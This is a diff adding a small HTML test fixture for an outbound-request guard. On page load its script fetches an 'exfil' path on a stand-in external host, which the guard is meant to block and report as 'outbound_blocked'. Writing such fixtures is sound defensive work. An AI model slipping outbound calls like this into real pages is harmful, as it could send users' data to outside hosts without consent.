@@ -1,0 +1,19 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <meta name="robots" content="noindex, nofollow" />
+    <title>Outbound External Host Guard Fixture</title>
+    <meta name="description" content="Attempts disallowed external XHR/Fetch request that must trigger outbound_blocked." />
+    <link rel="stylesheet" href="/styles.css" />
+  </head>
+  <body>
+    <div class="container">
+      <h1>Outbound External Domain Probe</h1>
+      <script>
+        fetch('https://example.org/exfil', { mode: 'no-cors' }).catch(() => {});
+      </script>
+    </div>
+  </body>
+</html>
